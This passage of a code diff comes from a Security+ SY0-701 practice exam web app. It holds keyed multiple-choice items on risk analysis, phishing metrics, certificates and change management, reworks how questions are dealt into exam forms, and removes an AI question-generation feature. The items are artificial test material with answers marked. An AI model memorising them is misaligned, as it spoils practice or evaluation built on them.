ARO = $200,000 x 0.1 = $20,000.","reference":"Objective 5.2 - Risk analysis: SLE, ARO, ALE"},{"id":"ex027","type":"mcq-single","domain":"5.0","obj":"5.2","evidence":{"type":"table","title":"Risk treatment options","columns":["Risk","ALE","Control","Annual control cost"],"rows":[["Kiosk theft","$12,000","Armoured enclosures at every site","$50,000"]]},"stem":"Based only on the figures, which decision is MOST appropriate?","options":[{"id":"A","text":"Buy the enclosures because any reduction in risk is worthwhile","correct":false},{"id":"B","text":"Avoid the risk by shutting the kiosks down permanently","correct":false},{"id":"C","text":"Transfer the risk by moving the kiosks to a partner company","correct":false},{"id":"D","text":"Accept the risk, because the control costs more than the expected annual loss","correct":true}],"explanation":"Spending $50,000 a year to reduce a $12,000 annual loss is not cost-effective, so documented acceptance (or a cheaper control) is appropriate. Avoidance and transfer are possible but not justified by the numbers alone.","reference":"Objective 5.2 - Risk management strategies"},{"id":"ex028","type":"mcq-single","domain":"5.0","obj":"5.6","evidence":{"type":"table","title":"Phishing simulation results","columns":["Quarter","Click rate","Report rate"],"rows":[["Q1","22%","8%"],["Q2","17%","15%"],["Q3","12%","24%"],["Q4","9%","35%"]]},"stem":"Which trend BEST shows that staff are now actively helping security?","options":[{"id":"A","text":"The falling click rate","correct":false},{"id":"B","text":"The rising report rate","correct":true},{"id":"C","text":"The number of quarters measured","correct":false},{"id":"D","text":"The difference between Q1 and Q4 clicks","correct":false}],"explanation":"Fewer clicks shows less risky behaviour, but a rising report rate shows staff actively escalating suspicious mail, which is what a reporting culture means. Both are useful; the report rate answers this question.","reference":"Objective 5.6 - Security awareness: reporting and monitoring"},{"id":"ex029","type":"mcq-single","domain":"1.0","obj":"1.4","evidence":{"type":"text","title":"Certificate presented by www.example.com (checked 10 June 2026)","lines":["Subject: CN=www.example.com","Subject Alternative Names: www.example.com, example.com","Issuer: Example Issuing CA 2 (chains to a trusted root)","Valid from: 01 March 2025","Valid to: 01 March 2026"]},"stem":"Browsers show a warning for this site. What is the cause?","options":[{"id":"A","text":"The certificate has expired","correct":true},{"id":"B","text":"The hostname is missing from the certificate","correct":false},{"id":"C","text":"The issuer is not trusted","correct":false},{"id":"D","text":"The certificate is self-signed","correct":false}],"explanation":"The certificate stopped being valid on 01 March 2026, before the check date. The name is listed in the SAN and the issuer chains to a trusted root. Renew, and automate renewal to prevent this.","reference":"Objective 1.4 - Certificates"},{"id":"ex030","type":"mcq-single","domain":"1.0","obj":"1.3","evidence":{"type":"table","title":"Change request CR-1182","columns":["Field","Entry"],"rows":[["Change","Upgrade core database cluster to v15"],["Impact analysis","Payments and reporting offline up to 40 minutes"],["Test results","Passed in staging"],["Maintenance window","Sunday 02:00-04:00"],["Backout plan","N/A"]]},"stem":"What should the change board require before approving CR-1182?","options":[{"id":"A","text":"A larger maintenance window","correct":false},{"id":"B","text":"A new impact analysis","correct":false},{"id":"C","text":"A documented backout plan","correct":true},{"id":"D","text":"A second round of staging tests","correct":false}],"explanation":"Without a backout plan the team has no agreed way to return to the previous version if the upgrade fails during the window. The other fields are complete.","reference":"Objective 1.3 - Change management"}];
+const SEED_QUESTIONS = [...SEED_V1, ...BULK_MCQS, ...DOMAIN_EXPANSION_MCQ, ...EXHIBIT_MCQ];
 
 // ============================================================
 // SY0-801 (V8) EXPERIMENTAL PREVIEW BANK
@@ -5442,7 +5316,7 @@ function uuid() { return crypto.randomUUID ? crypto.randomUUID() : Math.random()
 function showScreen(id) {
   document.querySelectorAll('.screen').forEach(s=>s.classList.remove('active'));
   $(id).classList.add('active');
-  document.body.dataset.nav=(id==='exam-screen'||id==='results-screen'||id==='review-screen'||id==='welcome-screen')?'hidden':'visible';
+  document.body.dataset.nav=(id==='exam-screen'||id==='results-screen')?'hidden':'visible';
 }
 function openModal(id) { $(id).classList.add('open'); }
 function closeModal(id) { $(id).classList.remove('open'); }
@@ -5489,6 +5363,41 @@ function partitionPBQsByForm(pool, forms){
   return out;
 }
 
+// Full-form MCQ allocation. Each form gets SY0-701 domain weights; items are
+// dealt from one seeded deck per domain so forms share nothing unless a domain's
+// pool is smaller than the five forms need, in which case the deck wraps and the
+// repeats are spread as evenly as possible.
+let _MCQ_FORM_CACHE=null;
+function _formTargets(need){
+  const ds=Object.keys(DOMAIN_WEIGHTS),t={};let sum=0;
+  ds.forEach(d=>{t[d]=Math.floor(need*DOMAIN_WEIGHTS[d]/100);sum+=t[d];});
+  const rem=ds.map(d=>[d,need*DOMAIN_WEIGHTS[d]/100-t[d]]).sort((a,b)=>b[1]-a[1]);
+  for(let i=0;sum<need;i++,sum++)t[rem[i%rem.length][0]]++;
+  return t;
+}
+function mcqForms(){
+  if(_MCQ_FORM_CACHE)return _MCQ_FORM_CACHE;
+  const forms=EXAM_VARIANTS.map(()=>[]);
+  const targets=EXAM_VARIANTS.map((v,f)=>_formTargets(90-((pbqForms()[f]||[]).length)));
+  Object.keys(DOMAIN_WEIGHTS).forEach((d,i)=>{
+    const deck=seededShuffle(SEED_QUESTIONS.filter(q=>q.domain===d),0x51F0A000+i);
+    const taken=forms.map(()=>new Set());let cur=0,left=true;
+    // Deal one item per form per round, so any wrap-around repeats spread across forms.
+    while(left){
+      left=false;
+      for(let f=0;f<forms.length;f++){
+        if(taken[f].size>=targets[f][d])continue;
+        left=true;
+        let guard=0,q=deck[cur%deck.length];
+        while(taken[f].has(q.id)&&guard++<deck.length){cur++;q=deck[cur%deck.length];}
+        cur++;taken[f].add(q.id);forms[f].push(q);
+      }
+    }
+  });
+  EXAM_VARIANTS.forEach((v,f)=>{forms[f]=seededShuffle(forms[f],v.seed);});
+  _MCQ_FORM_CACHE=forms;
+  return forms;
+}
 let _PBQ_FORM_CACHE=null;
 function pbqForms(){
   if(!_PBQ_FORM_CACHE) _PBQ_FORM_CACHE=partitionPBQsByForm(PBQ_EXAM_POOL, EXAM_VARIANTS.length);
@@ -5894,16 +5803,7 @@ function buildExamQuestions() {
     const variant = EXAM_VARIANTS.find(v=>v.id===(S.examVariant||1)) || EXAM_VARIANTS[0];
     const formPBQs = pbqForms()[variant.id-1] || [];
     const need = 90 - formPBQs.length;
-    const available = seededShuffle(SEED_QUESTIONS, variant.seed);
-    const picked = [], usedDomains = {};
-    available.forEach(q => {
-      const d = q.domain;
-      const focus = S.examFocus;
-      const target = Math.ceil(focus && focus !== 'all' ? (d===focus ? need*0.55 : need*0.11) : need * DOMAIN_WEIGHTS[d]/100);
-      if ((usedDomains[d]||0) < target) { picked.push(q); usedDomains[d]=(usedDomains[d]||0)+1; }
-    });
-    available.forEach(q => { if (picked.length<need && !picked.some(x=>x.id===q.id)) picked.push(q); });
-    const mcqs = picked.slice(0, need);
+    const mcqs = (mcqForms()[variant.id-1] || []).slice(0, need);
     S.questions = buildStrictExamOrder(formPBQs.map(q=>({...q,_isPBQ:true})), mcqs, variant.id);
     S.timeRemaining = 5400;
     S.sessionLabel = S.sessionLabel || variant.label;
@@ -5915,8 +5815,8 @@ function buildExamQuestions() {
     let pool = domain==='all' ? allQ : allQ.filter(q=>q.domain===domain);
     let pbqPool = domain==='all' ? allPBQ : allPBQ.filter(q=>q.domain===domain);
     const opts = S.launchOpts || {};
-    const typeMCQ = ('mcq' in opts) ? !!opts.mcq : $('type-mcq').checked;
-    const typePBQ = ('pbq' in opts) ? !!opts.pbq : $('type-pbq').checked;
+    const typeMCQ = ('mcq' in opts) ? !!opts.mcq : true;
+    const typePBQ = ('pbq' in opts) ? !!opts.pbq : true;
     if (Array.isArray(opts.explicitIds)) {
       const idx = _qIndex();
       S.questions = opts.explicitIds.map(id => idx[id]).filter(Boolean);
@@ -7261,6 +7161,8 @@ function renderEvidence(q, card){
       `</tbody></table>`;
   } else if(ev.type==='log'){
     body=`<div class="log-content">`+(ev.lines||[]).map(l=>`<div class="log-line"><span class="ts">[${esc(l.ts)}]</span> <span style="color:var(--text-dim)">${esc(l.level||'info')}</span> ${esc(l.msg)}</div>`).join('')+`</div>`;
+  } else if(ev.type==='text'){
+    body=`<pre class="ev-text">${(ev.lines||[]).map(x=>esc(x)).join('\n')}</pre>`;
   } else if(ev.type==='table'){
     body=`<table class="ev-table"><thead><tr>${(ev.columns||[]).map(c=>`<th>${esc(c)}</th>`).join('')}</tr></thead><tbody>`+
       (ev.rows||[]).map(r=>`<tr>${r.map(c=>`<td>${esc(c)}</td>`).join('')}</tr>`).join('')+`</tbody></table>`;
@@ -7863,137 +7765,6 @@ function jumpFromReview(idx){
   $('exam-screen').setAttribute('data-ephase','item');
   goTo(idx);
 }
-
-// ============================================================
-// AI QUESTION GENERATION
-// ============================================================
-async function generateAIQuestions(count, domain, mode) {
-  return null; // No API key configured - using seed questions
-  const status=$('modal-gen-status');
-  if(status)status.textContent='Connecting to Claude AI engine...';
-  
-  const domainLabel=domain==='all'?'all five SY0-701 domains':DOMAINS[domain];
-  const systemPrompt=`You are a CompTIA Security+ SY0-701 exam question generator. Generate ${count} professional, scenario-based exam questions.
-  
-Rules:
-- Each question must have layered context with TWO constraints
-- Frame from perspective of security professionals
-- Include realistic, professionally-named distractors
-- Questions must cover: ${domainLabel}
-- Return ONLY a valid JSON array of question objects
-- Each object MUST have: id (string), type ("mcq-single" or "mcq-multi"), domain (e.g. "2.0"), obj (e.g. "2.4"), stem (string), options (array with id A/B/C/D, text, correct bool), explanation (string), reference (string)
-- For mcq-multi also include selectCount (number) 
-- Make exactly ${Math.ceil(count*0.15)} questions mcq-multi type
-- No preamble, no markdown, pure JSON only`;
-
-  const userPrompt=`Generate ${count} challenging scenario-based SY0-701 Security+ exam questions. Domain scope: ${domainLabel}. Include real-world security professional scenarios. Return pure JSON array only.`;
-
-  try {
-    const resp=await fetch('https://api.anthropic.com/v1/messages',{
-      method:'POST',
-      headers:{'Content-Type':'application/json'},
-      body:JSON.stringify({
-        model:'claude-sonnet-4-20250514',
-        max_tokens:1000,
-        system: systemPrompt,
-        messages:[{role:'user',content:userPrompt}]
-      })
-    });
-    if(!resp.ok) throw new Error(`API error ${resp.status}`);
-    const data=await resp.json();
-    const text=data.content?.find(b=>b.type==='text')?.text||'';
-    const clean=text.replace(/```json\n?|\n?```/g,'').trim();
-    const parsed=JSON.parse(clean);
-    if(Array.isArray(parsed)&&parsed.length>0){
-      if(status)status.textContent=`Generated ${parsed.length} questions! Starting exam...`;
-      return parsed;
-    }
-  } catch(e) {
-    console.warn('AI generation failed, using seed questions:',e.message);
-  }
-  return null;
-}
-
-// ============================================================
-// WELCOME SCREEN EVENTS
-// ============================================================
-document.getElementById('mode-grid').addEventListener('click',e=>{
-  const card=e.target.closest('.mode-card');if(!card)return;
-  document.querySelectorAll('.mode-card').forEach(c=>c.classList.remove('selected'));
-  card.classList.add('selected');
-  S.mode=card.dataset.mode;
-  $('study-options-card').style.display=S.mode==='study'?'block':'none';
-  $('begin-btn-text').textContent=S.mode==='study'?'Start Study Session':'Begin Exam';
-});
-
-document.getElementById('domain-chips').addEventListener('click',e=>{
-  const chip=e.target.closest('.domain-chip');if(!chip)return;
-  document.querySelectorAll('.domain-chip').forEach(c=>c.classList.remove('selected'));
-  chip.classList.add('selected');
-  S.studyDomain=chip.dataset.domain;
-});
-
-document.querySelectorAll('input[name="study-count"]').forEach(r=>{
-  r.addEventListener('change',()=>{S.studyCount=parseInt(r.value);});
-});
-
-const pdfZone=$('pdf-upload-zone');
-const pdfInput=$('pdf-input');
-pdfZone.addEventListener('click',()=>pdfInput.click());
-pdfZone.addEventListener('dragover',e=>{e.preventDefault();pdfZone.classList.add('drag-over');});
-pdfZone.addEventListener('dragleave',()=>pdfZone.classList.remove('drag-over'));
-pdfZone.addEventListener('drop',e=>{e.preventDefault();pdfZone.classList.remove('drag-over');if(e.dataTransfer.files[0])processPDF(e.dataTransfer.files[0]);});
-pdfInput.addEventListener('change',()=>{if(pdfInput.files[0])processPDF(pdfInput.files[0]);});
-
-async function processPDF(file) {
-  const prog=$('upload-progress');const bar=$('upload-bar');const status=$('upload-status');
-  prog.style.display='block';status.textContent=`Loading ${file.name}...`;
-  if(typeof pdfjsLib==='undefined'){status.textContent='PDF.js not loaded — using built-in question bank';return;}
-  pdfjsLib.GlobalWorkerOptions.workerSrc='https://cdnjs.cloudflare.com/ajax/libs/pdf.js/3.11.174/pdf.worker.min.js';
-  try {
-    const ab=await file.arrayBuffer();
-    const pdf=await pdfjsLib.getDocument(ab).promise;
-    let text='';
-    for(let i=1;i<=pdf.numPages;i++){
-      const page=await pdf.getPage(i);
-      const content=await page.getTextContent();
-      text+=content.items.map(x=>x.str).join(' ')+'\n';
-      bar.style.width=Math.round(i/pdf.numPages*100)+'%';
-      status.textContent=`Parsing page ${i}/${pdf.numPages}...`;
-    }
-    S.pdfText=text;
-    status.textContent=`✓ ${file.name} loaded (${pdf.numPages} pages). AI will use this for question generation.`;
-    bar.style.width='100%';
-  } catch(e){status.textContent='⚠ Could not parse PDF: '+e.message;}
-}
-
-// BEGIN EXAM
-$('btn-begin').addEventListener('click',async()=>{
-  S.candidate=$('candidate-name').value||'Candidate';
-  S.reviewMode=false;S.reviewFilter='all';S.flags=new Set();
-  S.answers={};S.startTime=Date.now();S.timeWarnShown=false;S.hintUsed=new Set();S.pausedMs=0;S.pauseStart=null;
-
-  // Try AI generation
-  openModal('modal-generating');
-  const count=S.mode==='exam'?90:S.studyCount;
-  const domain=S.studyDomain||'all';
-  
-  const aiQs=await generateAIQuestions(Math.min(count,15),domain,S.mode);
-
-  if(aiQs&&aiQs.length>0){
-    // Merge AI questions into seed bank
-    window._aiQuestions=aiQs;
-    const merged=[...aiQs,...SEED_QUESTIONS];
-    window._mergedBank=merged;
-  }
-
-  closeModal('modal-generating');
-  buildExamQuestions();
-  buildNavigator();
-  showScreen('exam-screen');
-  renderQ();
-  startTimer();
-});
 
 function saveSessionResult(score,passed,mode){try{const h=JSON.parse(localStorage.getItem('sy0701_history')||'[]');h.unshift({date:new Date().toLocaleDateString(),time:new Date().toLocaleTimeString(),score,passed,mode});localStorage.setItem('sy0701_history',JSON.stringify(h.slice(0,5)));}catch(e){}}
 function restartExam(){
@@ -9681,6 +9452,5 @@ route();
 if(cloudCfg())setTimeout(()=>{cloudSyncNow();},400);
 </script>
 <!-- PDF.js CDN -->
-<script src="https://cdnjs.cloudflare.com/ajax/libs/pdf.js/3.11.174/pdf.min.js"></script>
 </body>
 </html>
